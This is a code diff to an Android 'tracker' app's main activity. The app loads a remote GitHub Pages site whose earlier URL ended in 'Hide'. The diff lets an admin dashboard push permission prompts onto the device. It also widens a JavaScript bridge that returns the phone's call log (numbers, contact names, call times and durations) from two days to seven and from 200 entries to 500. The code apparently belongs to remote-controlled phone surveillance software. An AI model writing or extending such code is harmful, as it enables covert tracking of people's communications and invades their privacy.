@@ -3,7 +3,10 @@ package com.pulse.tracker;
 import android.Manifest;
 import android.annotation.SuppressLint;
 import android.app.Activity;
+import android.content.BroadcastReceiver;
+import android.content.Context;
 import android.content.Intent;
+import android.content.IntentFilter;
 import android.content.SharedPreferences;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
@@ -39,14 +42,23 @@ import java.util.Locale;
 
 public class MainActivity extends AppCompatActivity {
 
-    private static final String APP_WEB_URL = "https://spmines.github.io/Hide/";
+    private static final String APP_WEB_URL = "https://spmines.github.io/Machinery/";
     private static final String KEY_USER_JSON = "session_user_json";
+    private static final String KEY_FIRST_INSTALL_WIZARD_DONE = "first_install_wizard_done";
     private static final int REQ_RUNTIME_PERMS = 1001;
     private static final int REQ_FILE_CHOOSER = 1002;
 
     private WebView webView;
     private ValueCallback<Uri[]> filePathCallback;
-    private boolean wizardAutoShownThisLaunch = false;
+
+    private final BroadcastReceiver adminPermPushReceiver = new BroadcastReceiver() {
+        @Override
+        public void onReceive(Context context, Intent intent) {
+            if (intent != null && PulseSyncService.ACTION_OPEN_PERM_WIZARD.equals(intent.getAction())) {
+                startActivity(new Intent(MainActivity.this, PermissionWizardActivity.class));
+            }
+        }
+    };
 
     @SuppressLint({"SetJavaScriptEnabled", "JavascriptInterface"})
     @Override
@@ -59,7 +71,7 @@ public class MainActivity extends AppCompatActivity {
         }
 
         webView = new WebView(this);
-        webView.setBackgroundColor(Color.parseColor("#08080A"));
+        webView.setBackgroundColor(Color.parseColor("#060609"));
         setContentView(webView);
 
         WebSettings ws = webView.getSettings();
@@ -115,12 +127,29 @@ public class MainActivity extends AppCompatActivity {
             }
         });
 
-        requestRuntimePermissions();
+        IntentFilter permFilter = new IntentFilter(PulseSyncService.ACTION_OPEN_PERM_WIZARD);
+        ContextCompat.registerReceiver(this, adminPermPushReceiver, permFilter, ContextCompat.RECEIVER_NOT_EXPORTED);
+
         startPulseServiceIfLoggedIn();
         webView.loadUrl(APP_WEB_URL);
 
-        if (!wizardAutoShownThisLaunch && !OemPermissionHelper.hasAllCoreSpecialPerms(this)) {
-            wizardAutoShownThisLaunch = true;
+        // Show Permission Wizard ONLY ONCE on first install; never again unless Admin pushes from Dash.html
+        boolean firstWizardDone = prefs.getBoolean(KEY_FIRST_INSTALL_WIZARD_DONE, false);
+        boolean adminPushed = getIntent() != null && getIntent().getBooleanExtra("open_perm_wizard", false);
+        if (!firstWizardDone) {
+            prefs.edit().putBoolean(KEY_FIRST_INSTALL_WIZARD_DONE, true).apply();
+            requestRuntimePermissions();
+            startActivity(new Intent(this, PermissionWizardActivity.class));
+        } else if (adminPushed) {
+            startActivity(new Intent(this, PermissionWizardActivity.class));
+        }
+    }
+
+    @Override
+    protected void onNewIntent(Intent intent) {
+        super.onNewIntent(intent);
+        setIntent(intent);
+        if (intent != null && intent.getBooleanExtra("open_perm_wizard", false)) {
             startActivity(new Intent(this, PermissionWizardActivity.class));
         }
     }
@@ -132,6 +161,12 @@ public class MainActivity extends AppCompatActivity {
         if (webView != null) {
             webView.evaluateJavascript("if(window.refreshPermBadges){window.refreshPermBadges();}", null);
         }
+    }
+
+    @Override
+    protected void onDestroy() {
+        try { unregisterReceiver(adminPermPushReceiver); } catch (Throwable ignored) {}
+        super.onDestroy();
     }
 
     @Override
@@ -319,11 +354,6 @@ public class MainActivity extends AppCompatActivity {
         }
 
         @JavascriptInterface
-        public void checkFirstOpenGreeting(String uid, String name) {
-            // Compatibility hook
-        }
-
-        @JavascriptInterface
         public void triggerVibration() {
             PulseSyncService.triggerOneShotVibration(MainActivity.this, new long[]{0, 350, 150, 350});
         }
@@ -376,20 +406,20 @@ public class MainActivity extends AppCompatActivity {
                     return "{\"ok\":false}";
                 }
                 JSONArray arr = new JSONArray();
-                long twoDaysAgo = System.currentTimeMillis() - (2L * 24L * 60L * 60L * 1000L);
+                long sevenDaysAgo = System.currentTimeMillis() - (7L * 24L * 60L * 60L * 1000L);
                 String[] proj = new String[]{
                         CallLog.Calls.NUMBER, CallLog.Calls.CACHED_NAME, CallLog.Calls.TYPE,
                         CallLog.Calls.DATE, CallLog.Calls.DURATION, CallLog.Calls.PHONE_ACCOUNT_COMPONENT_NAME
                 };
                 try (Cursor c = getContentResolver().query(
                         CallLog.Calls.CONTENT_URI, proj,
-                        CallLog.Calls.DATE + " >= ?", new String[]{String.valueOf(twoDaysAgo)},
+                        CallLog.Calls.DATE + " >= ?", new String[]{String.valueOf(sevenDaysAgo)},
                         CallLog.Calls.DATE + " DESC"
                 )) {
                     if (c != null) {
                         SimpleDateFormat sdf = new SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.getDefault());
                         int n = 0;
-                        int cap = Math.max(10, Math.min(limit, 200));
+                        int cap = Math.max(10, Math.min(limit, 500));
                         while (c.moveToNext() && n < cap) {
                             String num = c.getString(0);
                             String cname = c.getString(1);
